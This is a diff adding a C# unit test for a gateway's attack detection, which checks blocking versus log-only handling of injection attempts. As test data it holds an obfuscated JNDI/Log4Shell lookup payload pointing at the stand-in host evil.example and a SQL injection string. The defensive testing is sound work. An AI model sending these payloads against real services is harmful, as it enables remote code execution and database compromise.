@@ -145,6 +145,29 @@ public sealed class RequestLogTests
         Assert.DoesNotContain("key-secret", bytes, StringComparison.Ordinal);
     }
 
+    [Fact]
+    public async Task A_new_check_blocks_and_in_log_only_mode_is_logged_as_would_block()
+    {
+        await using var gateway = new Gateway();
+        await gateway.InitializeAsync();
+        var jndi = "/?q=" + Uri.EscapeDataString("${${lower:j}ndi:ldap://evil.example/a}");
+
+        Assert.Equal(HttpStatusCode.Forbidden, await SendAsync(gateway, jndi)); // a new installation blocks
+
+        var configuration = (await gateway.Store.GetLastKnownGoodAsync(Ct))!.Configuration;
+        configuration.Settings.AttackDetection.JndiInjection = DetectionMode.LogOnly; // as an upgraded installation
+        Assert.True((await gateway.App.Services.GetRequiredService<IGatewayConfigurationService>().ActivateAsync(configuration, AuditActor.System("test"), null, Ct)).Succeeded);
+
+        Assert.Equal(HttpStatusCode.OK, await SendAsync(gateway, jndi));
+        Assert.Equal(HttpStatusCode.Forbidden, await SendAsync(gateway, "/?q=" + Uri.EscapeDataString("' OR '1'='1"))); // other categories still block
+
+        await WaitUntilAsync(() => Statistics(gateway).Written >= 3);
+        var rows = await RowsAsync(gateway);
+        Assert.Equal(("Blocked", "AttackBlocked", "jndi-lookup"), (rows[0].Action, rows[0].Event, rows[0].RuleName));
+        Assert.Equal(("Forwarded", "AttackDetected", "jndi-lookup"), (rows[1].Action, rows[1].Event, rows[1].RuleName));
+        Assert.StartsWith("JndiInjection in Query", rows[1].Detail, StringComparison.Ordinal);
+    }
+
     [Theory]
     [InlineData(BodyTooLargeAction.Refuse, HttpStatusCode.RequestEntityTooLarge, "Blocked", "BodyTooLarge")]
     [InlineData(BodyTooLargeAction.LogOnly, HttpStatusCode.OK, "Forwarded", "BodyTooLargeLogged")]
